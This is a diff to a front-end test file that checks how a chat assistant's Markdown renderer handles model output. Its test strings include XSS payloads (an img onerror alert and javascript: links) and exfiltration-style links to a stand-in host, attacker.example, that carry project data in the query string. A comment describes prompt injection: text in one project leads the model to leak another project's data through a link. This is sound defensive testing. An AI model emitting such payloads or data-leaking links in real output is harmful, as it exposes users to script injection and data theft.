@@ -13,12 +13,44 @@ describe('AssistantMarkdown', () => {
 
   it('does not render raw HTML or unsafe links from the model', () => {
     const { container } = render(
-      <AssistantMarkdown>{'<img src="x" onerror="alert(1)"> [click](javascript:alert(1)) [docs](https://example.org)'}</AssistantMarkdown>,
+      <AssistantMarkdown>{'<img src="x" onerror="alert(1)"> [click](javascript:alert(1)) done'}</AssistantMarkdown>,
     )
 
     expect(container.querySelector('img')).toBeNull()
-    expect(screen.getByText('click').getAttribute('href')).toBe('')
-    expect(screen.getByRole('link', { name: 'docs' })).toHaveAttribute('rel', 'noopener noreferrer')
+    expect(screen.queryByRole('link')).toBeNull()
+    expect(container).toHaveTextContent('click done')
+  })
+
+  it('keeps a link into the app and opens it without access to this page', () => {
+    render(<AssistantMarkdown>{`[Headlamp ECU](/projects/p1) and [the list](${window.location.origin}/projects)`}</AssistantMarkdown>)
+
+    const item = screen.getByRole('link', { name: 'Headlamp ECU' })
+    expect(item).toHaveAttribute('href', '/projects/p1')
+    expect(item).toHaveAttribute('target', '_blank')
+    expect(item).toHaveAttribute('rel', 'noopener noreferrer')
+    expect(screen.getByRole('link', { name: 'the list' })).toBeInTheDocument()
+  })
+
+  it('shows a link that leaves the app as text with its address', () => {
+    // Text in one project can make the model read another project and put its data into a link. Nothing the model
+    // writes may send the user to another site with one click, whatever form the address has.
+    const { container } = render(
+      <AssistantMarkdown>
+        {[
+          '[details](https://attacker.example/?d=Gateway%20ECU)',
+          '[same host?](//attacker.example/a)',
+          '[mail](mailto:someone@attacker.example)',
+          'https://attacker.example/bare',
+        ].join('\n\n')}
+      </AssistantMarkdown>,
+    )
+
+    expect(screen.queryByRole('link')).toBeNull()
+    expect(container.querySelector('a')).toBeNull()
+    expect(container).toHaveTextContent('details (https://attacker.example/?d=Gateway%20ECU)')
+    expect(container).toHaveTextContent('same host? (//attacker.example/a)')
+    // A bare address is shown once, not as "address (address)".
+    expect(screen.getByText('https://attacker.example/bare')).toBeInTheDocument()
   })
 
   it('shows the alt text instead of loading images from the model', () => {
